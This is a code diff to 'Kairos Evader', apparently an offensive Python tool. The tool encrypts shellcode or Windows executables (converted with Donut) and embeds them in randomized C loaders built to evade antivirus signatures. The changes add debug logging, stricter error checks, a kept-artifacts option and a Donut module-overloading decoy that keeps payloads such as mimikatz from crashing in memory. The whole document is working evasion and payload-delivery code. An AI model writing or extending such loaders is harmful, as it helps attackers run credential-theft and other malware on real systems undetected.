@@ -17,6 +17,7 @@ Usage:
     python3 kairos_evader.py --payload Program.exe --exe Program.exe --service --service-name VulnSvc
 """
 import argparse
+import contextlib
 import gzip
 import json
 import os
@@ -44,6 +45,7 @@ TOOL    = "Kairos Evader"
 
 WINBINDEX_API = "https://winbindex.m417z.com/data/by_filename_compressed/{}.json.gz"
 MS_SYMBOL_URL = "https://msdl.microsoft.com/download/symbols/{}/{}/{}"
+DEFAULT_DONUT_DECOY = r"C:\Windows\System32\ieframe.dll"
 
 
 # \u2500\u2500\u2500 Winbindex DLL Download \u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500
@@ -250,7 +252,7 @@ def generate_junk_functions(count=None):
 
 def generate_source(key: bytes, iv: bytes, fmt: str, delay: int, proxy_c: str = "",
                     service: bool = False, service_name: str = "KairosService",
-                    console: bool = False) -> str:
+                    console: bool = False, debug: bool = False) -> str:
     """Generate a randomized C loader source."""
     fn_decrypt   = rand_name(12)
     var_enc_size = rand_name(10)
@@ -262,6 +264,66 @@ def generate_source(key: bytes, iv: bytes, fmt: str, delay: int, proxy_c: str = 
     var_old_prot = rand_name(10)
     var_key_arr  = rand_name(10)
     var_iv_arr   = rand_name(10)
+    var_ntstatus = rand_name(10)
+
+    debug_helpers = r"""
+#ifdef KAIROS_DEBUG
+#include <stdio.h>
+#include <stdarg.h>
+static char g_logpath[MAX_PATH];
+static void klog(const char *fmt, ...) {
+    char buf[1024];
+    va_list ap;
+    va_start(ap, fmt);
+    vsnprintf(buf, sizeof(buf), fmt, ap);
+    va_end(ap);
+    if (g_logpath[0] == 0) {
+        char tmp[MAX_PATH];
+        DWORD n = GetTempPathA(MAX_PATH, tmp);
+        if (n > 0 && n + 16 < MAX_PATH) {
+            snprintf(g_logpath, MAX_PATH, "%skairos_debug.log", tmp);
+        } else {
+            strcpy(g_logpath, "kairos_debug.log");
+        }
+    }
+    HANDLE h = CreateFileA(g_logpath, FILE_APPEND_DATA, FILE_SHARE_READ, NULL,
+                           OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h != INVALID_HANDLE_VALUE) {
+        DWORD written = 0;
+        WriteFile(h, buf, (DWORD)strlen(buf), &written, NULL);
+        CloseHandle(h);
+    }
+    OutputDebugStringA(buf);
+}
+#define KLOG(...) klog(__VA_ARGS__)
+#ifndef KAIROS_CONSOLE
+static void kfatal(const char *msg) {
+    klog("FATAL: %s\n", msg);
+    MessageBoxA(NULL, msg, "Kairos Debug", MB_ICONERROR | MB_OK);
+}
+#else
+#define kfatal(msg) klog("FATAL: %s\n", msg)
+#endif
+static LONG WINAPI k_exc_filter(EXCEPTION_POINTERS *ep) {
+    klog("[!] unhandled exception code=0x%08lx addr=%p\n",
+         (unsigned long)ep->ExceptionRecord->ExceptionCode,
+         (void*)ep->ExceptionRecord->ExceptionAddress);
+#ifdef _WIN64
+    klog("[!] rip=%p rsp=%p\n",
+         (void*)ep->ContextRecord->Rip, (void*)ep->ContextRecord->Rsp);
+#else
+    klog("[!] eip=%p esp=%p\n",
+         (void*)ep->ContextRecord->Eip, (void*)ep->ContextRecord->Esp);
+#endif
+    return EXCEPTION_CONTINUE_SEARCH;
+}
+#define KINSTALL_FILTER() SetUnhandledExceptionFilter(k_exc_filter)
+#else
+#define KLOG(...) ((void)0)
+#define kfatal(msg) ((void)0)
+#define KINSTALL_FILTER() ((void)0)
+#endif
+"""
     key_hex = ", ".join(f"0x{b:02x}" for b in key)
     iv_hex  = ", ".join(f"0x{b:02x}" for b in iv)
     if delay > 0:
@@ -283,6 +345,7 @@ def generate_source(key: bytes, iv: bytes, fmt: str, delay: int, proxy_c: str = 
 #include <bcrypt.h>
 #include <string.h>
 #pragma comment(lib, "bcrypt.lib")
+{debug_helpers}
 extern unsigned char _binary_payload_enc_start[];
 extern unsigned char _binary_payload_enc_end[];
 unsigned char {var_key_arr}[] = {{ {key_hex} }};
@@ -290,34 +353,76 @@ unsigned char {var_iv_arr}[]  = {{ {iv_hex} }};
 {proxy_c}
 {junk_funcs}
 void {fn_decrypt}() {{
+    KINSTALL_FILTER();
 {delay_code}
 {generate_junk_lines()}
     DWORD {var_enc_size} = (DWORD)(_binary_payload_enc_end - _binary_payload_enc_start);
     BCRYPT_ALG_HANDLE {var_alg} = NULL;
     BCRYPT_KEY_HANDLE {var_key_h} = NULL;
     ULONG {var_cb_plain} = 0;
+    NTSTATUS {var_ntstatus} = 0;
 {generate_junk_lines()}
-    BCryptOpenAlgorithmProvider(&{var_alg}, BCRYPT_AES_ALGORITHM, NULL, 0);
-    BCryptSetProperty({var_alg}, BCRYPT_CHAINING_MODE, (PUCHAR)BCRYPT_CHAIN_MODE_CBC,
+    KLOG("[*] loader start: enc_size=%lu\\n", (unsigned long){var_enc_size});
+    {var_ntstatus} = BCryptOpenAlgorithmProvider(&{var_alg}, BCRYPT_AES_ALGORITHM, NULL, 0);
+    KLOG("[*] BCryptOpenAlgorithmProvider status=0x%08lx\\n", (unsigned long){var_ntstatus});
+    if ({var_ntstatus} != 0) {{
+        kfatal("BCryptOpenAlgorithmProvider failed");
+        return;
+    }}
+    {var_ntstatus} = BCryptSetProperty({var_alg}, BCRYPT_CHAINING_MODE, (PUCHAR)BCRYPT_CHAIN_MODE_CBC,
                       sizeof(BCRYPT_CHAIN_MODE_CBC), 0);
-    BCryptGenerateSymmetricKey({var_alg}, &{var_key_h}, NULL, 0, {var_key_arr}, sizeof({var_key_arr}), 0);
+    KLOG("[*] BCryptSetProperty status=0x%08lx\\n", (unsigned long){var_ntstatus});
+    if ({var_ntstatus} != 0) {{
+        kfatal("BCryptSetProperty failed");
+        BCryptCloseAlgorithmProvider({var_alg}, 0);
+        return;
+    }}
+    {var_ntstatus} = BCryptGenerateSymmetricKey({var_alg}, &{var_key_h}, NULL, 0, {var_key_arr}, sizeof({var_key_arr}), 0);
+    KLOG("[*] BCryptGenerateSymmetricKey status=0x%08lx\\n", (unsigned long){var_ntstatus});
+    if ({var_ntstatus} != 0) {{
+        kfatal("BCryptGenerateSymmetricKey failed");
+        BCryptCloseAlgorithmProvider({var_alg}, 0);
+        return;
+    }}
     unsigned char* {var_plain} = (unsigned char*)VirtualAlloc(
         NULL, {var_enc_size}, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE
     );
     if (!{var_plain}) {{
+        KLOG("[!] VirtualAlloc failed: err=%lu\\n", (unsigned long)GetLastError());
+        kfatal("VirtualAlloc failed");
         BCryptDestroyKey({var_key_h});
         BCryptCloseAlgorithmProvider({var_alg}, 0);
         return;
     }}
+    KLOG("[*] VirtualAlloc(%lu) -> %p\\n", (unsigned long){var_enc_size}, {var_plain});
 {generate_junk_lines()}
     UCHAR {var_tmp_iv}[16];
     memcpy({var_tmp_iv}, {var_iv_arr}, 16);
-    BCryptDecrypt({var_key_h}, _binary_payload_enc_start, {var_enc_size}, NULL,
+    {var_ntstatus} = BCryptDecrypt({var_key_h}, _binary_payload_enc_start, {var_enc_size}, NULL,
                   {var_tmp_iv}, sizeof({var_tmp_iv}), {var_plain}, {var_enc_size}, &{var_cb_plain},
                   BCRYPT_BLOCK_PADDING);
+    KLOG("[*] BCryptDecrypt status=0x%08lx plain_size=%lu\\n",
+         (unsigned long){var_ntstatus}, (unsigned long){var_cb_plain});
+    if ({var_ntstatus} != 0 || {var_cb_plain} == 0) {{
+        kfatal("BCryptDecrypt failed");
+        BCryptDestroyKey({var_key_h});
+        BCryptCloseAlgorithmProvider({var_alg}, 0);
+        return;
+    }}
+    KLOG("[*] plain first bytes: %02x %02x %02x %02x %02x %02x %02x %02x\\n",
+         {var_plain}[0], {var_plain}[1], {var_plain}[2], {var_plain}[3],
+         {var_plain}[4], {var_plain}[5], {var_plain}[6], {var_plain}[7]);
     DWORD {var_old_prot};
-    VirtualProtect({var_plain}, {var_cb_plain}, PAGE_EXECUTE_READ, &{var_old_prot});
+    if (!VirtualProtect({var_plain}, {var_cb_plain}, PAGE_EXECUTE_READ, &{var_old_prot})) {{
+        KLOG("[!] VirtualProtect(RX) failed: err=%lu\\n", (unsigned long)GetLastError());
+        kfatal("VirtualProtect(RX) failed");
+        BCryptDestroyKey({var_key_h});
+        BCryptCloseAlgorithmProvider({var_alg}, 0);
+        return;
+    }}
+    KLOG("[*] calling shellcode at %p\\n", {var_plain});
     ((void(*)()){var_plain})();
+    KLOG("[*] shellcode returned\\n");
     BCryptDestroyKey({var_key_h});
     BCryptCloseAlgorithmProvider({var_alg}, 0);
 }}
@@ -497,6 +602,23 @@ def detect_pe_arch(pe_path: str):
         return None
 
 
+def pe_has_fptable(pe_path: str) -> bool:
+    """Return True if the PE has a .fptable section (recent MSVC UCRT)."""
+    if HAS_PEFILE:
+        try:
+            pe = pefile.PE(pe_path, fast_load=True)
+            found = any(s.Name.rstrip(b"\x00").lower() == b".fptable" for s in pe.sections)
+            pe.close()
+            return found
+        except Exception:
+            pass
+    try:
+        with open(pe_path, "rb") as f:
+            return b".fptable" in f.read(0x2000)
+    except OSError:
+        return False
+
+
 # Donut CLI switches mapped to the keyword arguments accepted by the
 # donut-shellcode Python module. None means the value is managed by Kairos
 # Evader (input/output/format) and is ignored.
@@ -580,8 +702,38 @@ def parse_donut_args(extra_args: str) -> dict:
     return opts
 
 
+def _strip_donut_input_args(tokens: list) -> list:
+    """Drop Donut input options; Kairos supplies -i itself for CLI runs."""
+    filtered = []
+    i = 0
+    while i < len(tokens):
+        token = tokens[i]
+        if token in ("-i", "--input", "--file"):
+            i += 2 if i + 1 < len(tokens) else 1
+            continue
+        if (token.startswith(("--input=", "--input:", "--file=", "--file:"))):
+            i += 1
+            continue
+        if token.startswith("-i") and len(token) > 2 and not token.startswith("--"):
+            i += 1
+            continue
+        filtered.append(token)
+        i += 1
+    return filtered
+
+
+def _has_donut_decoy_arg(tokens: list) -> bool:
+    """Return True if Donut CLI tokens already specify a decoy module."""
+    for token in tokens:
+        if token in ("-j", "--decoy"):
+            return True
+        if token.startswith(("-j", "--decoy=", "--decoy:")) and len(token) > 2:
+            return True
+    return False
+
+
 def pe_to_shellcode(pe_path: str, donut_bin: str = None, arch: str = "x64",
-                    extra_args: str = "") -> bytes:
+                    extra_args: str = "", donut_decoy: str = None) -> bytes:
     """Convert a Windows PE (EXE/DLL/.NET assembly) into raw Donut shellcode."""
     backend, donut_path = find_donut(donut_bin)
     if not backend:
@@ -597,10 +749,19 @@ def pe_to_shellcode(pe_path: str, donut_bin: str = None, arch: str = "x64",
     if backend == "cli":
         with tempfile.TemporaryDirectory() as tmpdir:
             out_path = os.path.join(tmpdir, "donut.bin")
-            cmd = [donut_path, "-f", "1", "-a", str(arch_code), "-o", out_path]
+            cmd = [donut_path, "-f", "1", "-a", str(arch_code), "-o", out_path,
+                   "-i", os.path.abspath(pe_path)]
+            extra_tokens = []
             if extra_args:
-                cmd.extend(shlex.split(extra_args))
-            cmd.append(os.path.abspath(pe_path))
+                try:
+                    extra_tokens = shlex.split(extra_args)
+                except ValueError as e:
+                    print(f"  [!] Invalid --donut-args: {e}")
+                    sys.exit(1)
+            extra_tokens = _strip_donut_input_args(extra_tokens)
+            if donut_decoy and not _has_donut_decoy_arg(extra_tokens):
+                cmd.extend(["-j", donut_decoy])
+            cmd.extend(extra_tokens)
             result = subprocess.run(cmd, capture_output=True, text=True)
             if result.returncode != 0 or not os.path.isfile(out_path):
                 print(f"  [!] Donut failed (exit {result.returncode}):")
@@ -622,6 +783,8 @@ def pe_to_shellcode(pe_path: str, donut_bin: str = None, arch: str = "x64",
             if "arch" in module_opts:
                 module_opts.pop("arch")
                 print("  [!] Ignoring architecture in --donut-args \u2014 use --donut-arch")
+        if donut_decoy and "decoy" not in module_opts:
+            module_opts["decoy"] = donut_decoy
         try:
             shellcode = donut.create(file=os.path.abspath(pe_path), arch=arch_code,
                                      **module_opts)
@@ -638,11 +801,12 @@ def pe_to_shellcode(pe_path: str, donut_bin: str = None, arch: str = "x64",
 
 
 def load_payload(payload_path: str, donut_bin: str = None, donut_arch: str = "x64",
-                 donut_args: str = "") -> bytes:
+                 donut_args: str = "", donut_decoy: str = None) -> bytes:
     """Read raw shellcode, or convert a PE input into shellcode first."""
     if is_pe_payload(payload_path):
         print(f"  [*] PE payload detected: {os.path.basename(payload_path)}")
-        return pe_to_shellcode(payload_path, donut_bin, donut_arch, donut_args)
+        return pe_to_shellcode(payload_path, donut_bin, donut_arch, donut_args,
+                               donut_decoy)
     with open(payload_path, "rb") as f:
         return f.read()
 
@@ -679,7 +843,8 @@ def encrypt_payload(shellcode: bytes) -> tuple:
 def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool,
           service: bool = False, service_name: str = "KairosService",
           donut_bin: str = None, donut_arch: str = "x64", donut_args: str = "",
-          console: bool = None):
+          console: bool = None, debug: bool = False, keep_temp: str = None,
+          donut_decoy: str = None):
     """Encrypt payload and compile into the specified format."""
     loader_arch = "x86" if donut_arch == "x86" else "x64"
     if loader_arch == "x86":
@@ -693,6 +858,7 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
         obj_format = "pe-x86-64"
         obj_bfd_arch = "i386:x86-64"
 
+    console_specified = console is not None
     if console is None:
         # Keep console payloads attached to a console so their output and
         # errors are visible; raw shellcode stays silent by default.
@@ -700,6 +866,13 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
                    and pe_subsystem(payload_path) == 3)
     elif fmt != "exe":
         console = False
+
+    if fmt == "exe" and not is_pe_payload(payload_path) and not console:
+        print("  [!] Raw shellcode payload: building a GUI (no-console) EXE.")
+        print("      Payload stdout/stderr and interactive prompts will NOT be visible.")
+        print("      If the payload is a console app (e.g. mimikatz) rebuild with --console.")
+        if not console_specified:
+            print("      (You did not specify --console/--gui; default for raw shellcode is silent.)")
 
     # \u2500\u2500\u2500 Handle DLL proxying \u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500
     proxy_c = ""
@@ -740,12 +913,19 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
         print("  [!] --proxy is only supported with --dll, ignoring")
 
     # \u2500\u2500\u2500 Encrypt and build \u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500
-    shellcode = load_payload(payload_path, donut_bin, donut_arch, donut_args)
+    shellcode = load_payload(payload_path, donut_bin, donut_arch, donut_args,
+                             donut_decoy)
     encrypted, key, iv = encrypt_payload(shellcode)
     source = generate_source(key, iv, fmt, delay, proxy_c, service, service_name,
-                             console)
+                             console, debug)
 
-    with tempfile.TemporaryDirectory() as tmpdir:
+    if keep_temp:
+        os.makedirs(keep_temp, exist_ok=True)
+        with open(os.path.join(keep_temp, "payload_raw.bin"), "wb") as f:
+            f.write(shellcode)
+        print(f"  [*] Keeping build artifacts in {keep_temp}")
+    tmpdir_ctx = contextlib.nullcontext(keep_temp) if keep_temp else tempfile.TemporaryDirectory()
+    with tmpdir_ctx as tmpdir:
         enc_path = os.path.join(tmpdir, "payload.enc")
         obj_path = os.path.join(tmpdir, "payload_enc.o")
         c_path   = os.path.join(tmpdir, "loader.c")
@@ -777,6 +957,11 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
 
         compile_cmd = [compiler, "-O2"]
 
+        if debug:
+            compile_cmd.append("-DKAIROS_DEBUG=1")
+        if console:
+            compile_cmd.append("-DKAIROS_CONSOLE=1")
+
         if fmt == "dll":
             compile_cmd += ["-shared"]
 
@@ -794,6 +979,8 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
             compile_cmd.append(asm_path)
 
         compile_cmd.append("-lbcrypt")
+        if debug:
+            compile_cmd.append("-luser32")
         if service:
             compile_cmd.append("-ladvapi32")
 
@@ -818,6 +1005,10 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
     if service:
         print(f"  [+] Service mode: dispatcher registered as \"{service_name}\"")
         print(f"  [+] Falls back to direct execution when not started by the SCM")
+    if debug:
+        print("  [+] Debug logging enabled \u2014 writes to %TEMP%\\kairos_debug.log on target")
+    if keep_temp:
+        print(f"  [+] Build artifacts saved to: {keep_temp}")
     print(f"  [+] Unique binary \u2014 rebuild anytime for a fresh signature")
 
 
@@ -862,6 +1053,29 @@ def main():
         metavar="ARGS",
         default="",
         help='Extra arguments passed to Donut, e.g. -c Namespace.Class -m Method -p "arg1 arg2"'
+    )
+    parser.add_argument(
+        "--donut-decoy",
+        metavar="PATH",
+        nargs="?",
+        const=DEFAULT_DONUT_DECOY,
+        default=None,
+        help="Use Donut module overloading (-j PATH) for PE payloads. Fixes in-memory "
+             "crashes of recent-SDK PEs (e.g. mimikatz) whose UCRT calls "
+             "VirtualProtect(PAGE_READWRITE) on .fptable (Donut issue #173). "
+             f"With no PATH uses {DEFAULT_DONUT_DECOY}"
+    )
+    parser.add_argument(
+        "--debug",
+        action="store_true",
+        default=False,
+        help="Build loader with runtime diagnostics: checks BCrypt/VirtualProtect results and logs to %%TEMP%%\\kairos_debug.log"
+    )
+    parser.add_argument(
+        "--keep-temp",
+        metavar="DIR",
+        default=None,
+        help="Keep generated build artifacts (loader.c, payload.enc, payload_raw.bin, etc.) in DIR"
     )
     parser.add_argument(
         "--proxy",
@@ -966,17 +1180,31 @@ def main():
         if not has_params and pe_subsystem(args.payload) == 3:
             print("  [*] No payload arguments supplied \u2014 the PE will run with an empty command line")
             print("      Use --donut-args '-p \"...\"' if the payload expects arguments")
+        if args.donut_decoy is None and pe_has_fptable(args.payload):
+            extra_has_decoy = False
+            if args.donut_args:
+                try:
+                    extra_has_decoy = "decoy" in parse_donut_args(args.donut_args)
+                except ValueError:
+                    extra_has_decoy = ("-j" in args.donut_args
+                                       or "--decoy" in args.donut_args)
+            if not extra_has_decoy:
+                print("  [!] PE has a .fptable section (recent MSVC/UCRT). Donut's default")
+                print("      WCX mapping can crash these before entry (Donut issue #173).")
+                print("      Use --donut-decoy (module overloading via ieframe.dll).")
 
     check_tools(arch)
 
     if args.dll:
         build(args.payload, args.dll, "dll", args.delay, args.proxy,
               donut_bin=args.donut, donut_arch=arch, donut_args=args.donut_args,
-              console=args.console)
+              console=args.console, debug=args.debug, keep_temp=args.keep_temp,
+              donut_decoy=args.donut_decoy)
     else:
         build(args.payload, args.exe, "exe", args.delay, args.proxy, args.service, args.service_name,
               donut_bin=args.donut, donut_arch=arch, donut_args=args.donut_args,
-              console=args.console)
+              console=args.console, debug=args.debug, keep_temp=args.keep_temp,
+              donut_decoy=args.donut_decoy)
 
     print()
 
